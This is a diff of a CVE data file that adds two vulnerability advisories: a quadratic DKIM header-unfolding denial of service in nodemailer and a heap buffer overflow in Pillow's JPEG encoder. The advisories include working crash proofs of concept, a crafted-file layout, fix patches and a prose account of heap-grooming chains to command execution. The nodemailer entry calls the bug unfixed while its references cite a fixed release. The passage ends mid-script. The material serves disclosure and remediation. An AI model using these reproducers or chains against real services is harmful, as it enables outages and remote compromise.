@@ -12,907 +12,930 @@
   },
   "cves": [
     {
-      "id": "CVE-2003-1155",
-      "summary": "X-CD-Roast 0.98 alpha10 through alpha14 allows local users to overwrite arbitrary files via a symlink attack on an unknown file.",
+      "id": "CVE-2026-110871",
+      "summary": "## Summary\n\nWhen nodemailer DKIM-signs an outbound message, its DKIM message parser unfolds RFC 5322 header continuation lines with a loop that concatenates each continuation line onto the preceding line and then re-tests the anchored regex `/^[ \\t]/` against the growing merged line on every iteration. Re-testing the regex against the ever-growing accumulated line forces a full string flatten proportional to the accumulated length on each iteration, yielding O(n^2) CPU in the number of continuation lines. An application user who influences the size of a header that folds into many continuation lines (most naturally a large recipient list, but also a long custom header, Subject, or References) can drive tens of thousands of continuation lines and block the single-threaded Node.js event loop for seconds during signing, a repeatable denial of service.\n\n## Root Cause\n\nThe invariant that signing a message performs work linear in the message size is violated in the header-unfolding step. In `src/dkim/message-parser.ts`, `parseHeaders()` splits the buffered header block into `lines` and iterates backward; for each line matching the continuation pattern `/^[ \\t]/`, it does `lines[i - 1] += '\\n' + lines[i]` and `lines.splice(i, 1)`. The dominant cost is not the array splice: iterating backward keeps each splice near the shrinking tail, so it shifts only the few trailing header lines. The quadratic cost is the anchored regex test `/^[ \\t]/.test(lines[i])` (together with the `+=` concatenation) evaluated against the growing merged line on every iteration. The `+=` builds an O(1) rope, but the next iteration's regex test forces a full flatten of the entire accumulated line, so the total cost is the sum over all continuation lines, which is O(n^2). The header block is buffered by `checkHeaders` without any size or line-count cap; the DKIM signer's `MAX_MESSAGE_SIZE` and `cacheTreshold` knobs gate the body stream only, not the header block, so nothing bounds the number of continuation lines fed to the loop.\n\n```text\nAffected file and function (verified at the published v10.0.9 artifact, in src/ and compiled verbatim into the published dist output):\n- src/dkim/message-parser.ts: MessageParser.parseHeaders (the continuation-unfold loop that re-tests /^[ \\t]/ against the growing merged line)\n```\n\n## Impact\n\nAn attacker or user who can make an outbound, DKIM-signed message carry a header that folds into a large number of continuation lines can freeze the sending Node.js process during signing. Because Node.js is single-threaded, the synchronous unfold loop starves the entire event loop, halting all other work in the process, and it is repeatable on every such message. The natural lever is a large recipient list: nodemailer's own MIME composer folds a To or Cc value at column 76 into space-prefixed continuation lines, and the count scales linearly with the number of recipients, so a caller-supplied recipient list (common in bulk-mail, notification, and multi-tenant email APIs) turns into tens of thousands of continuation lines. The single precondition is that DKIM signing is enabled, which is a mainstream deliverability configuration. Independent reproduction on Node.js 24 measured roughly 2.8 seconds of event-loop blocking at about 20,000 continuation lines and roughly 11.5 seconds at about 40,000, scaling quadratically; the full composer-to-signer chain with a 60,000-recipient To header blocked for roughly 6.6 seconds. The applications that cap recipient count or header size shrink the exposed population but do not change the per-message availability impact once a large header is accepted.\n\n## Proof of Concept\n\n`Node.js 24; the shipped DKIM signer (require('nodemailer/lib/dkim')) or the exact unfold loop.`\n\nSteps: (1) construct a message whose header block contains one header value folded into many space-prefixed continuation lines (for example by supplying a very large recipient list, which nodemailer's MIME composer folds automatically); (2) DKIM-sign it and observe the event loop stall while `parseHeaders` unfolds the block. A minimal microbenchmark of the exact unfold logic demonstrates the complexity:\n\n```js\n// Reproduces the parseHeaders unfold loop verbatim (Node 24).\nfunction unfold(headerBlock) {\n    const lines = headerBlock.split(/\\r?\\n/);\n    for (let i = lines.length - 1; i > 0; i--) {\n        if (/^[ \\t]/.test(lines[i])) {\n            lines[i - 1] += '\\n' + lines[i];\n            lines.splice(i, 1);\n        }\n    }\n    return lines;\n}\nfunction run(n) {\n    let block = 'To: a@b.c\\r\\n';\n    for (let i = 0; i < n; i++) block += ' cont-' + i + '@example.com,\\r\\n';\n    for (let k = 0; k < 5; k++) block += 'X-H' + k + ': v\\r\\n';\n    const t = Date.now();\n    unfold(block);\n    return Date.now() - t;\n}\nfor (const n of [5000, 10000, 20000, 40000]) console.log(n, run(n) + 'ms');\n```\n\n```text\n5000   27ms\n10000  542ms\n20000  2853ms\n40000  11503ms\n(2x input yields roughly 4x-5x time: quadratic. The cost is the regex re-flatten of the growing merged line, not the splice.)\n```\n\n## Attack Chain\n\n1. **Exposure:** An application DKIM-signs outbound mail (a mainstream deliverability configuration, enabled per transport or per message) for a message whose header size is influenced by a user, for example a large recipient list, a long custom header, Subject, or References.\n2. **Control:** The attacker or user controls the size of that header. The MIME composer folds it deterministically at column 76 into space-prefixed continuation lines that match the continuation pattern, so the continuation-line count scales linearly with the supplied size.\n3. **Path:** Signing pipes the composed message through the DKIM MessageParser; `checkHeaders` buffers the whole header block into `rawHeaders` and calls `parseHeaders()`, the single sink, on every signed message.\n4. **Guard:** No header-size or line-count cap exists between the input and the sink; the signer's body-only size thresholds do not apply to the header block.\n5. **Primitive:** The unfold loop re-tests the anchored regex against the growing merged line on each continuation line, forcing a full flatten per iteration and yielding O(n^2) synchronous CPU.\n6. **Result:** Event-loop starvation of the single-threaded sending process for an attacker-scaled duration, repeatable per message: a denial of service.\n\n## Bypass Evidence\n\nThe relevant guard would be a cap on header-block size or continuation-line count before unfolding. A search of the DKIM module confirms none exists: `checkHeaders` accumulates header chunks unbounded until the header terminator, and the only size knobs (`MAX_MESSAGE_SIZE`, `cacheTreshold`) are checked against the body stream, not the header block. The strongest disproof attempt was that the backward `splice` makes the loop cheap for a single consecutive folded block (so it would not be quadratic); this was refuted by a mechanism-isolation benchmark: removing the splice entirely leaves the loop just as slow (about 11 seconds at 40,000 lines), while precomputing the continuation test on the original lines so the growing merged line is never re-tested collapses it to a few milliseconds. This proves the quadratic driver is the regex re-flatten of the accumulated line, not the array shift, and confirms the loop is quadratic even for a single consecutive folded block. No published advisory covers this file: the disclosed complexity issues all live in the address parser and recipient-normalization code, and the DKIM message parser has never received a complexity fix.\n\n## Affected Versions\n\n- `Ecosystem: npm`\n- `Package: nodemailer`\n- `Confirmed affected range: <= 10.0.9`\n- `Latest release checked: nodemailer 10.0.9 (npm registry; vulnerable code verified at git tag v10.0.9 and in the published dist output)`\n- `Fix status: not fixed (no released version removes the quadratic unfold or caps header size)`\n\nThe unfold loop is long-standing DKIM code that predates the address-parser complexity fix family, so the exact introducing release is not positively established and the lower bound is left open; the upper bound is verified against the current published artifact, which is vulnerable with no fix.\n\n## Suggested Fix\n\nEnforce linear-time header unfolding and bound the header block. The key correction is to stop re-scanning the growing accumulated line: classify each line's continuation status on the original split lines before merging, and build the unfolded value with an array plus a single join rather than repeatedly re-testing and concatenating the growing string. Simply replacing `splice` with a filter or two-pointer compaction while still re-testing the merged line would not fix the issue, because the regex re-flatten of the accumulated line is the quadratic driver. Independently, impose a configurable maximum on the buffered header-block size or continuation-line count in the message parser and fail closed when it is exceeded, so an oversized folded header cannot force unbounded work. As an interim mitigation, applications should cap recipient counts and header-value sizes for messages that will be DKIM-signed.\n\nReported by zx (GitHub: @manus-pi).",
+      "cvssScore": 6.5,
+      "severity": "Medium",
+      "published": "2026-10-22",
+      "modified": "2026-10-22",
+      "cwe": {
+        "cwe_id": "CWE-400",
+        "name": "Uncontrolled Resource Consumption"
+      },
+      "references": [
+        "https://github.com/nodemailer/nodemailer/security/advisories/GHSA-39m8-27wv-hr27",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-110871",
+        "https://github.com/nodemailer/nodemailer/commit/28a5909cec27646cb001dc7e97a8f5d26c973078",
+        "https://github.com/nodemailer/nodemailer/releases/tag/v10.0.10",
+        "https://www.vulncheck.com/advisories/nodemailer-3.0.0-before-10.0.10-quadratic-dkim-header-unfolding-denial-of-service"
+      ],
+      "vulnerableProducts": [
+        "nodemailer npm"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-96778",
+      "summary": "```\n============================================================================\nHeap buffer overflow writing JPEG comment after ICC profile fills buffer\nLocation: src/libImaging/JpegEncode.c:330  in ImagingJpegEncode()\nCommit:   a707c6b21c313880d0771e54965d142dd42358b6\n============================================================================\n```\n\nA heap buffer overflow in Pillow's JPEG encoder lets anyone who can supply an image write up to 64 KB of bytes they choose, followed by the rest of the compressed image, past the end of a 64 KB heap buffer. The target is any application that re-saves the image as JPEG while keeping its colour profile. The reliable result is that the Python process is killed outright rather than raising an exception. Because the overwritten memory sits directly in front of function pointers that the encoder calls next, this could allow code execution, though the attached reproducer demonstrates only the crash.\n\nThe bug is in `ImagingJpegEncode()` in `src/libImaging/JpegEncode.c`. State 4 (line 330) calls `jpeg_write_marker()` for the COM comment marker without checking that the output buffer has room. Meanwhile, `JpegImagePlugin._save()` sizes that buffer from the EXIF and ICC/XMP data only and reserves nothing for the comment. When a 65498-byte ICC profile fills the 65536-byte buffer exactly, libjpeg's `emit_byte()` stores one byte past the end and then decrements `free_in_buffer` from 0. The `size_t` counter wraps, so the marker, the comment and the entire compressed image are written out of bounds.\n\nTriggering it takes only a valid JPEG (or PNG) carrying that profile and any comment, passed through `Image.open()` and then `im.save(..., \"JPEG\", icc_profile=im.info.get(\"icc_profile\"))`. That is the documented way to preserve colour. The comment is forwarded from `im.info` automatically, and no non-default setting is involved.\n\nThe attached reproducer re-saves such a file on the stock build, and the process dies with SIGSEGV. An identical file without the comment saves normally. An ASan build of Pillow will not flag this, because the stray writes happen inside the system libjpeg-turbo. Valgrind does report it, as an invalid write immediately after the 65569-byte allocation.\n\nThe unguarded call was introduced in e50ae85ea406 (\"Use jpeg_write_marker to write comment\", 2022-12-05) and first shipped in 9.4.0.\n\n## Details\n\n`ImagingJpegEncode()` (`src/libImaging/JpegEncode.c`) is a resumable state machine that fills a caller-supplied output buffer of `bytes` bytes and returns when it is full. State 4 writes the JPEG COM marker with `jpeg_write_marker()` without first checking that the buffer has any room left. When the preceding state 3 — the verbatim copy of the \"extra\" APP segments (ICC profile / XMP) — ends exactly at the last byte of the buffer, `jpeg_write_marker()` is entered with `free_in_buffer == 0`. libjpeg's `emit_byte()` stores the byte first and tests `--free_in_buffer == 0` afterwards, so the `size_t` counter wraps to 2^64-1 instead of triggering the \"buffer full\" path, and the 4-byte marker header, the whole comment, and then (state 5) the DQT/SOF/DHT/SOS headers and the entire entropy-coded image are written linearly past the end of the 65536-byte heap buffer allocated in `src/encode.c`.\n\nA JPEG laid out as\n\n```\nFFD8                                   SOI\nFFE2 <len> \"ICC_PROFILE\\0\" 01 01 <65498 bytes>     -> im.info[\"icc_profile\"]\nFFFE <len> <comment, any length 1..65533>           -> im.info[\"comment\"]\n<any baseline RGB JPEG body>\n```\n\nopened with `Image.open()` and re-saved with the usual colour-profile-preserving call\n\n```python\nim.save(out, \"JPEG\", icc_profile=im.info.get(\"icc_profile\"))\n```\n\nkills the Python process on the stock build at this commit: glibc aborts with `realloc(): invalid next size` / `corrupted size vs. prev_size`, or the process takes SIGSEGV inside `jpeg_write_marker`/`jpeg_write_scanlines`. Stopping at `JpegEncode.c:330` in gdb shows `next_output_byte - buf == 65536`, `free_in_buffer == 0`, `comment_size == 65533` before the call, and `next_output_byte - buf == 131073`, `free_in_buffer == 18446744073709486079` after it — 65537 bytes already written beyond a 65536-byte buffer before a single scanline has been encoded. An ASan build of Pillow does not flag this, because the out-of-bounds stores happen inside the (uninstrumented) system libjpeg-turbo; valgrind does, reporting `Invalid write ... 0 bytes after a block of size 65,569` from `jpeg_write_marker` called at `JpegEncode.c:330` before aborting on the corrupted heap metadata.\n\n### Code path\n\nThe buffer. `JpegImagePlugin._save()` sizes the encoder buffer from the metadata it is about to emit, allowing one spare byte after the extra block and nothing for the comment:\n\n```python\n# src/PIL/JpegImagePlugin.py:859-862\n    else:\n        # The EXIF info needs to be written as one block, + APP1, + one spare byte.\n        # Ensure that our buffer is big enough. Same with the icc_profile block.\n        bufsize = max(len(exif) + 5, len(extra) + 1)\n```\n\n`ImageFile._save()` then takes `max(MAXBLOCK, bufsize, width*4)` (`src/PIL/ImageFile.py:662`, `MAXBLOCK = 65536`), and `_encode()` allocates exactly that: `buf = PyBytes_FromStringAndSize(NULL, bufsize)` (`src/encode.c:134`; the real-file path `_encode_to_file()` does `malloc(bufsize)` at `src/encode.c:190`). For the input above `len(extra) == 65516`, so the buffer is 65536 bytes. The `optimize`/`progressive` branch just above (`JpegImagePlugin.py:846-858`) is not immune: its `bufsize` adds `w*h` (or `2*w*h`), but the image dimensions and the ICC length both come from the file, so an exact fit is still constructible there (e.g. with a 19×1 image).\n\nThe \"+1 spare byte\" does not account for what libjpeg itself has already put in the buffer: in state 1 `jpeg_start_compress(&cinfo, TRUE)` (`JpegEncode.c:279`) emits SOI + JFIF APP0, 20 bytes for an RGB source. State 3 then copies the extra block, clamped to the space remaining:\n\n```c\n// src/libImaging/JpegEncode.c:302-337\n        case 3:\n            if (context->extra) {\n                unsigned int n = context->extra_size - context->extra_offset;\n                if (n > context->destination.pub.free_in_buffer) {\n                    n = context->destination.pub.free_in_buffer;\n                }\n                memcpy(context->destination.pub.next_output_byte, context->extra + context->extra_offset, n);\n                context->destination.pub.next_output_byte += n;\n                context->destination.pub.free_in_buffer -= n;\n                context->extra_offset += n;\n                if (context->extra_offset >= context->extra_size) {\n                    state->state++;                 // done -> fall into case 4, even with free_in_buffer == 0\n                } else {\n                    break;\n                }\n            } …\n\n        case 4:\n            if (context->comment) {\n                jpeg_write_marker(&context->cinfo, JPEG_COM,\n                                  (unsigned char *)context->comment, context->comment_size);   // :330 — no space check\n            }\n            state->state++;\n\n        case 5:\n            if (1024 > context->destination.pub.free_in_buffer) {   // passes: free_in_buffer is now ~2^64\n                break;\n            }\n            … jpeg_write_scanlines(…) …\n```\n\nEvery other emitting state is guarded — state 2 requires `rawExifLen + 5 <= free_in_buffer` (`:287`), state 5 requires 1024 free bytes (`:340`), state 6 requires 100 (`:368`). State 4 has no guard at all. The unguarded `jpeg_write_marker()` call was introduced in `e50ae85ea406` (\"Use jpeg_write_marker to write comment\", 2022-12-05) and first shipped in 9.4.0; at 9.3.0 the same input re-saves correctly.\n\nWith 20 header bytes plus 65516 extra bytes the copy consumes the buffer to the byte (`free_in_buffer == 0`) and, because the extra block is complete, control falls straight into state 4. One re-wrapped ICC APP2 segment costs 18 bytes of overhead (`JpegImagePlugin.py:788-806`), hence the 65498-byte profile payload. Pillow's destination manager cannot suspend (`empty_output_buffer()` returns FALSE, `JpegEncode.c:45-48`), which is why a *nearly* full buffer is harmless: with 1..N free bytes the comment write decrements `free_in_buffer` to 0 part-way, libjpeg raises `JERR_CANT_SUSPEND`, and the save fails with `OSError: broken data stream`. Only the exact-fit case skips that check, because libjpeg-turbo's marker writer is\n\n```c\n/* jcmarker.c */\n  *(dest->next_output_byte)++ = (JOCTET)val;\n  if (--dest->free_in_buffer == 0) { if (!(*dest->empty_output_buffer)(cinfo)) ERREXIT(cinfo, JERR_CANT_SUSPEND); }\n```\n\ni.e. it writes `buf[65536]` first and then wraps the counter. From there nothing limits the stream: the comment (up to 65533 attacker-chosen bytes) is written verbatim, state 5's 1024-byte check passes against the wrapped counter, and `jpeg_write_scanlines()` appends the full compressed image (≈100 KB for a 256×256 noisy source; proportional to the picture for larger ones). If the process survives that, `ImagingJpegEncode()` returns `next_output_byte - buf` (≈167000) as the byte count and `_encode()` calls `_PyBytes_Resize(&buf, 167199)` on the 65536-byte object, which is where glibc usually notices the smashed neighbouring chunk.\n\nAll three ingredients come from the file. `JpegImagePlugin` reassembles APP2 `ICC_PROFILE` chunks into `im.info[\"icc_profile\"]` (`:238-241`) and stores the COM payload in `im.info[\"comment\"]` (`:194`); `_save()` forwards the comment on its own — `comment = info.get(\"comment\", im.info.get(\"comment\"))` (`:808`) — so the application only has to pass the ICC profile through, which is the standard way to keep colours correct when re-encoding (`docs/handbook/image-file-formats.rst:608`). Unlike `exif` and `xmp`, there is no length check on the comment in `_save()`. A PNG source works the same way: its `iCCP` chunk becomes `im.info[\"icc_profile\"]` and a `tEXt` chunk keyed `comment` becomes `im.info[\"comment\"]` (and, being zlib-compressed, the file is only ~60 KB); that variant was also confirmed to crash. `thumbnail()` and `convert()` carry `im.info` along, so the usual `open → thumbnail → convert(\"RGB\") → save(\"JPEG\", icc_profile=…)` handler reaches the same state. `xmp=` and `extra=` feed the same `extra` block (33 bytes of overhead for the XMP APP1) and reach the same state. If the application also forwards EXIF, the exact-fit condition becomes `len(extra) + len(exif) + 4 == 65516`, both lengths again taken from the file. The comment length is irrelevant to triggering: a 17-byte `\"Created with GIMP\"` comment crashes the stock build just as reliably (SIGSEGV in `jpeg_write_scanlines`), it only changes how many of the out-of-bounds bytes are chosen verbatim by the attacker.\n\n### What lies behind the buffer\n\nThe buffer is `PyBytes_FromStringAndSize(NULL, 65536)` = `malloc(65569)`, a 0x10030-byte glibc chunk, so `buf[65536]` is the first byte of the next chunk's header. In the same `encode()` call, right after that allocation, `jpeg_start_compress()` `malloc`s libjpeg's PERMANENT pool (chunk 0xa40) and IMAGE pool (chunk 0x3f00); on a groomed or fresh heap these sit directly behind the buffer. The next thing `ImagingJpegEncode()` does after the COM write (`JpegEncode.c:352`; the state-5 room check passes because `free_in_buffer` has wrapped) is call `jpeg_write_scanlines()`, which dispatches through the method tables in that IMAGE pool before any allocator call touches the heap. In the SIGSEGV layout observed on the stock build the fault is at `jpeg_write_scanlines+133: call *0x8(%rax)` with `%rax` pointing just past the end of the buffer at memory now holding comment bytes — an indirect call through a function pointer (`cinfo->main->process_data`) read from bytes the file supplied.\n\n## Impact\n\nAny service that accepts JPEG uploads and re-encodes them as JPEG while preserving the embedded ICC profile (`icc_profile=im.info.get(\"icc_profile\")` — thumbnailers, CMS and e-commerce image pipelines, Django/Flask upload handlers) can be made to perform a linear heap overwrite starting immediately after a 65536-byte buffer: 4 marker bytes, then up to 65533 bytes taken verbatim from the file's COM segment, then tens to hundreds of kilobytes of compressed image data. No non-default Pillow setting is involved and the file is an otherwise valid 140–210 KB JPEG that decodes normally. The dependable outcome is termination of the worker process by SIGSEGV or a glibc heap-consistency abort (not a Python exception), i.e. denial of service of everything that process serves.\n\nIt does not stop at a crash. Both the length and the content of the first 64 KB written out of bounds are attacker-chosen, the victim buffer is an ordinary `malloc` chunk, and what `jpeg_start_compress()` allocates directly behind it — libjpeg's PERMANENT and IMAGE pools, including the method pointers `jpeg_write_scanlines()` calls through immediately afterwards — is predictable. Against a long-lived stdlib-`http.server` worker running exactly the handler above (stock `/src` build, CPython 3.12 / glibc 2.36 / libjpeg62-turbo 2.1.5, ASLR/PIE/NX on, default Pillow settings, worker as root, attacker as uid 65534 given only the service address), this overflow was driven to shell command execution by the worker in two independent ways once library base addresses were known: (a) a JPEG with ~2400 APPn spray segments (heap grooming), the 65498-byte ICC profile and a 3020-byte COM whose bytes re-image the two libjpeg pools so that the real `grayscale_convert()` copies a chosen 384-byte scanline over `_PyRuntime`, setting `allocators.obj_arena.free = system` with `ctx` = the command — the request returns 200, the worker keeps serving, and the next pymalloc arena release runs the command (14/14 and 15/15 runs on fresh workers); (b) a 28-byte COM that rewrites the `size`/`next` of a groomed free tcache chunk sitting right behind the buffer so that Pillow's own `malloc(comment_size)` in the next JPEG save (`src/encode.c:1250`) returns `_imaging.so`'s writable `.got.plt`, the comment replaces `free` with `system`, and the encoder's cleanup `free(context->comment)` at `JpegEncode.c:376` runs the command (14/14, deterministic once groomed). The address knowledge came from separate memory-disclosure bugs in Pillow's TIFF paths that return library pointers in output pixels/tags; those are independent defects with their own fixes, but any such disclosure — present or future — is enough, and this overflow is the only memory *write* either chain needs. Fixing it reduces those leaks to disclosures rather than footholds.\n\n## Reproducing\n\n`repro` is a single Python script. It uses the Pillow already built in `/src` and needs no rebuild. Run it as `./repro`. The last line of output is `BUG` or `OK`.\n\nThe script builds a valid 256×256 baseline JPEG from deterministic noise, so the compressed image data comes to about 100 KB. Right after SOI it adds an APP2 `ICC_PROFILE` segment (sequence 1 of 1) with a payload of `65536 - 20 - 18 = 65498` bytes. When Pillow re-encodes the image, libjpeg first writes 20 bytes of SOI and JFIF APP0, and then Pillow copies the re-wrapped ICC segment: 18 bytes of header plus the payload. Together those fill the 65536-byte encoder buffer to the last byte. The constants at the top of the script spell out this arithmetic.\n\nEach file goes through the same application code in a child `python3 -X faulthandler` process:\n\n```python\nim = Image.open(BytesIO(data))\nim.save(BytesIO(), \"JPEG\", icc_profile=im.info[\"icc_profile\"])\n```\n\n1. **Control.** The file has the ICC profile but no COM segment. The save returns normally with exit status 0, which shows that the exact-fit ICC profile alone is harmless.\n2. **PoC.** This is the same file plus a COM segment of 65533 `C` bytes. `JpegImagePlugin._save()` forwards `im.info[\"comment\"]` automatically. Case 4 of `ImagingJpegEncode()` writes the COM marker into the full buffer, the `free_in_buffer` counter wraps, and the comment and the entire compressed image are written past the end of the heap buffer.\n\nExpected output: the control prints `save returned normally` and `-> exit status 0`. For the PoC, faulthandler prints `Fatal Python error: Segmentation fault` (sometimes a glibc message such as `realloc(): invalid next size` followed by `Aborted`). The Python stack ends in `ImageFile._encode_tile` called from `im.save`, then `-> exit status -11` (or `-6`), and finally `BUG`. The verdict is `BUG` only if the PoC child was killed by a signal. A normal return or a Python exception such as `OSError` gives `OK`.\n\n## Suggested fix\n\nThe attached patch guards state 4 the way state 2 guards the EXIF marker: before calling `jpeg_write_marker()` it requires room for the 4-byte marker header plus the comment plus libjpeg's one-byte slack (`emit_byte` must never bring `free_in_buffer` to 0 with a non-suspending destination), and otherwise returns to the caller for a fresh buffer:\n\n```diff\na/src/libImaging/JpegEncode.c\n+++ b/src/libImaging/JpegEncode.c\n@@ -327,6 +327,11 @@\n         case 4:\n \n             if (context->comment) {\n+                // check for comment len + 'COM' header bytes\n+                if (context->comment_size + 5 >\n+                    context->destination.pub.free_in_buffer) {\n+                    break;\n+                }\n                 jpeg_write_marker(\n```\n\nThe encoder then returns with the buffer full, `_encode_tile()` calls it again with an empty buffer, and the comment is emitted there. The C hunk is not sufficient on its own: state 4, like state 2, relies on the Python side guaranteeing that an *empty* buffer is always large enough, and a 65533-byte comment needs 65538 bytes against a 65536-byte `MAXBLOCK` buffer — with only the C guard the encoder returns 0 bytes and no error forever and `_encode_tile()` spins. The patch therefore also changes `JpegImagePlugin._save()` to reserve `len(comment) + 5` in both sizing branches (added to `bufsize` in the `optimize`/`progressive` branch, and as a third term of the `max()` in the plain branch), and normalises the comment to `bytes` first (`str` is UTF-8-encoded, `None` becomes `b\"\"`) so the length is exact for non-ASCII `str` comments; `encode.c` already UTF-8-encodes `str` via `z#`, so the bytes written are unchanged. A side effect visible to users: comments of up to 65533 bytes now save successfully in cases that previously raised `OSError: broken data stream` because the default buffer was too small. The patch adds `test_icc_big_comment` to `Tests/test_file_jpeg.py`, which round-trips a 65533-byte comment with ICC profiles sized around the exact-fit boundary; it crashes (or raises `OSError`) on the unpatched tree and passes with the patch. With the patch applied to a clean tree and rebuilt, the reproducer no longer triggers, and `Tests/test_file_jpeg.py` and `Tests/test_file_mpo.py` pass.\n\nThe C guard still depends on the Python sizing to avoid a 0-byte/no-error busy loop, exactly as state 2 already does. A more defensive variant would fail with `IMAGING_CODEC_MEMORY` instead of `break` when the marker does not fit and nothing has been written to the current buffer yet (`next_output_byte == buf`), so that a sizing mistake in any caller can never turn into a busy loop. It would also be consistent with `exif`/`xmp` handling for `_save()` to reject comments longer than `MAX_BYTES_IN_MARKER` (65533) with `ValueError(\"Comment is too long\")` rather than leaving it to libjpeg's `JERR_BAD_LENGTH` → `OSError`.\n\nIndependently, the \"+ 1 spare byte\" / \"+ 5\" reasoning in `_save()` under-counts by the 18–20 bytes `jpeg_start_compress()` writes before the EXIF/extra blocks; that is what lets attacker-sized metadata land the buffer on an exact boundary in the first place. The attached patch does not change that accounting.\n\n## The patch\n\nCheck free output-buffer space before writing the JPEG COM marker in ImagingJpegEncode, and size the encoder buffer for the comment in JpegImagePlugin._save\n\nApplies to `src/libImaging/JpegEncode.c` at the commit above.\n\n```diff\ndiff --git a/Tests/test_file_jpeg.py b/Tests/test_file_jpeg.py\nindex b361aef2e..f884883c4 100644\na/Tests/test_file_jpeg.py\n+++ b/Tests/test_file_jpeg.py\n@@ -227,6 +227,16 @@ class TestFileJpeg:\n         im1 = self.roundtrip(hopper(), icc_profile=icc_profile)\n         assert im1.info.get(\"icc_profile\") == (icc_profile or None)\n \n+    def test_icc_big_comment(self) -> None:\n+        # The ICC profile may fill the encoder buffer exactly, in which case the\n+        # comment has to be written to the next buffer\n+        comment = b\"C\" * 65533\n+        for n in range(ImageFile.MAXBLOCK - 40, ImageFile.MAXBLOCK - 30):\n+            icc_profile = b\"I\" * n\n+            im = self.roundtrip(hopper(), icc_profile=icc_profile, comment=comment)\n+            assert im.info[\"icc_profile\"] == icc_profile\n+            assert im.info[\"comment\"] == comment\n+\n     def test_large_icc_meta(self, tmp_path: Path) -> None:\n         # https://github.com/python-pillow/Pillow/issues/148\n         # Sometimes the meta data on the icc_profile block is bigger than\ndiff --git a/src/PIL/JpegImagePlugin.py b/src/PIL/JpegImagePlugin.py\nindex 4b8d34ca3..1d9f4c2fa 100644\na/src/PIL/JpegImagePlugin.py\n+++ b/src/PIL/JpegImagePlugin.py\n@@ -805,7 +805,9 @@ def _save(im: Image.Image, fp: IO[bytes], filename: str | bytes) -> None:\n             )\n             i += 1\n \n-    comment = info.get(\"comment\", im.info.get(\"comment\"))\n+    comment = info.get(\"comment\", im.info.get(\"comment\")) or b\"\"\n+    if isinstance(comment, str):\n+        comment = comment.encode()\n \n     # \"progressive\" is the official name, but older documentation\n     # says \"progression\"\n@@ -856,10 +858,13 @@ def _save(im: Image.Image, fp: IO[bytes], filename: str | bytes) -> None:\n             bufsize += len(exif) + 5\n         if extra:\n             bufsize += len(extra) + 1\n+        if comment:\n+            bufsize += len(comment) + 5\n     else:\n         # The EXIF info needs to be written as one block, + APP1, + one spare byte.\n-        # Ensure that our buffer is big enough. Same with the icc_profile block.\n-        bufsize = max(len(exif) + 5, len(extra) + 1)\n+        # Ensure that our buffer is big enough. Same with the icc_profile block\n+        # and the comment (COM marker).\n+        bufsize = max(len(exif) + 5, len(extra) + 1, len(comment) + 5)\n \n     ImageFile._save(\n         im, fp, [ImageFile._Tile(\"jpeg\", (0, 0, *im.size), 0, rawmode)], bufsize\ndiff --git a/src/libImaging/JpegEncode.c b/src/libImaging/JpegEncode.c\nindex 098e431fc..b6771c6ec 100644\na/src/libImaging/JpegEncode.c\n+++ b/src/libImaging/JpegEncode.c\n@@ -327,6 +327,11 @@ ImagingJpegEncode(Imaging im, ImagingCodecState state, UINT8 *buf, int bytes) {\n         case 4:\n \n             if (context->comment) {\n+                // check for comment len + 'COM' header bytes\n+                if (context->comment_size + 5 >\n+                    context->destination.pub.free_in_buffer) {\n+                    break;\n+                }\n                 jpeg_write_marker(\n                     &context->cinfo,\n                     JPEG_COM,\n```\n\n## The reproducer\n\n<details>\n<summary>Reproducer — <code>repro</code>, 3,343 bytes (click to open)</summary>\n\nIts last line is `BUG` when the issue triggers and `OK` when it does not. Re-run on a clean build of that commit it printed `BUG`.\n\n```python\n#!/usr/bin/env python3\n# Pillow heap buffer overflow in ImagingJpegEncode() (src/libImaging/JpegEncode.c, case 4).\n#\n# Re-saving a JPEG with its own ICC profile, the usual \"keep the colours\" re-encode:\n#     im = Image.open(f); im.save(out, \"JPEG\", icc_profile=im.info[\"icc_profile\"])\n# If the ICC segment fills the 65536-byte encoder buffer to the last byte, the COM\n# marker (forwarded from im.info[\"comment\"] automatically) is written with\n# free_in_buffer == 0. libjpeg stores the byte, then decrements the counter, which\n# wraps to ~2^64, and the comment plus the whole compressed image go past the end\n# of the heap buffer. The Python process dies with SIGSEGV or a glibc abort.\n#\n# Runs against the stock build in /src, no rebuild. Takes about 2 seconds.\nimport random\nimport struct\nimport subprocess\nimport sys\nfrom io import BytesIO\n\nfrom PIL import Image\n\n# Output-buffer layout at the moment the COM marker is written:\nENCODER_BUFFER = 65536  # ImageFile.MAXBLOCK; _save() never makes it bigger here\nJFIF_HEADER = 20  # SOI + JFIF APP0, written by jpeg_start_compress()\nICC_OVERHEAD = 18  # FFE2 <len> \"ICC_PROFILE\\0\" <seq> <count>\nICC_PAYLOAD = ENCODER_BUFFER - JFIF_HEADER - ICC_OVERHEAD  # 65498: exact fit\nCOMMENT = b\"C\" * 65533  # largest legal COM; content and length chosen by the file\n\n# What the victim application does with an uploaded file, run in a child process\n# so that we can see it die.\nRESAVE = \"\"\"\nimport sys\nfrom io import BytesIO\nfrom PIL import Image\nim = Image.open(BytesIO(sys.stdin.buffer.read()))\nim.save(BytesIO(), \"JPEG\", icc_profile=im.info[\"icc_profile\"])\nprint(\"save returned normally\")\n\"\"\"\n\ndef segment(marker, payload):\n    return bytes([0xFF, marker]) + struct.pack(\">H\", len(payload) + 2) + payload\n\ndef make_jpeg(with_comment):\n    \"\"\"A valid 256x256 JPEG: an ICC profile of ICC_PAYLOAD bytes, optionally a COM.\"\"\"\n    noise = random.Random(1234).randbytes(256 * 256 * 3)  # ~100 KB of image data\n    out = BytesIO()\n    Image.frombytes(\"RGB\", (256, 256), noise).save(out, \"JPEG\", quality=95)\n    plain = out.getvalue()\n\n    icc = segment(0xE2, b\"ICC_PROFILE\\0\\x01\\x01\" + b\"I\" * ICC_PAYLOAD)\n    com = segment(0xFE, COMMENT) if with_comment else b\"\"\n    return plain[:2] + icc + com + plain[2:]  # splice in right after SOI\n\ndef resave(jpeg):\n    # -X faulthandler: on a fatal signal, print where in Python the child died\n    cmd = [sys.executable, \"-X\", \"faulthandler\", \"-c\", RESAVE]\n    r = subprocess.run(cmd, input=jpeg, capture_output=True)\n    print((r.stdout + r.stderr).decode(errors=\"replace\").strip())\n    print(f\"-> exit status {r.returncode}\")\n    return r.returncode\n\n# Control: the same file without a COM segment re-saves fine, so the buffer\n# sizing and the ICC profile on their own are harmless.\nprint(\"Control: re-save the JPEG without a comment\")\nresave(make_jpeg(with_comment=False))\n\n# 